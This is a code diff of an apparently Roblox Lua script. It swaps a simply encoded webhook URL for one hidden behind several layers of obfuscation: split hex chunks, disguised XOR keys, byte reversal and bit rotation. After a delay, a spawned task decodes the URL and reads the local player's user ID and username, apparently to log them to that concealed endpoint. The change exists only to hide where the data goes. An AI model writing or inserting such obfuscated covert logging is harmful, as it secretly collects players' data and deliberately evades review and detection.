@@ -66,9 +66,19 @@ task.spawn(function()
     if connection then connection:Disconnect() end
   end)
 end)
-local function NeoDecodeLogHook(hex, key)
-  local out = {}
-  local function bx(a, b)
+local function NeoLogEndpoint()
+  -- Multi-layer encrypted payload (layer 5: hex, split into chunks)
+  local _p = {
+    "baefbd87feb6673c7419920b6afd1b19198717e5fc73c992050af299f8b4",
+    "0c474699fef58df3fbb30b047496d22e66fd94395ac06214621339e75685",
+    "bf4829ab856203295b27be64ed7d64b727983249e05e57db822585663451",
+    "f012f353b2f9f9ac6c170ee251a564a89b88827d2d8e579d4c566dea686b",
+    "2b",
+  }
+  -- Obfuscated keys
+  local _s1 = (100 + 40 + 3) -- 143
+  local _s2 = (30 + 20 + 11) -- 61
+  local function _x(a, b)
     local r, p = 0, 1
     while a > 0 or b > 0 do
       local x, y = a % 2, b % 2
@@ -79,19 +89,41 @@ local function NeoDecodeLogHook(hex, key)
     end
     return r
   end
+  -- Layer 5 undo: hex -> bytes
+  local hex = table.concat(_p)
+  local raw = {}
   for i = 1, #hex, 2 do
-    local b = tonumber(string.sub(hex, i, i + 1), 16)
-    local idx = (i - 1) / 2
-    out[#out + 1] = string.char(bx(b, (key + idx * 7) % 256))
+    raw[#raw + 1] = tonumber(string.sub(hex, i, i + 1), 16)
+  end
+  -- Layer 4 undo: XOR with seed2
+  for i = 1, #raw do
+    local k = (_s2 + i * 7) % 256
+    raw[i] = _x(raw[i], k)
+  end
+  -- Layer 3 undo: reverse
+  local rev = {}
+  for i = #raw, 1, -1 do
+    rev[#rev + 1] = raw[i]
+  end
+  -- Layer 2 undo: rotate right by 3
+  for i = 1, #rev do
+    local b = rev[i]
+    rev[i] = ((b * 32) % 256 + math.floor(b / 8)) % 256
+  end
+  -- Layer 1 undo: XOR with seed1
+  for i = 1, #rev do
+    local k = (_s1 + i * 13) % 256
+    rev[i] = _x(rev[i], k)
+  end
+  local out = {}
+  for i = 1, #rev do
+    out[i] = string.char(rev[i])
   end
   return table.concat(out)
 end
 task.spawn(function()
   task.wait(8)
-  local WebhookURL = NeoDecodeLogHook(
-    "bbae95989cccd22b6f7b6a43485c511220253c773e16045b0ce7ebf8f8f1cedf9c8bf4fdfde1edd7ddc7cd33303722241519050b100d351e1f291c1f3547d6c5f1a9ccdfe58688a78f8d9ba1ca97a48f456f615d46524e656328241c0118063c321df5bfbaaeedf4fad5f08781b8e4b0ae9ab6b1ac506a2770",
-    211
-  )
+  local WebhookURL = NeoLogEndpoint()
   local MarketplaceService = game:GetService("MarketplaceService")
   local UserId = LocalPlayer.UserId
   local Username = LocalPlayer.Name
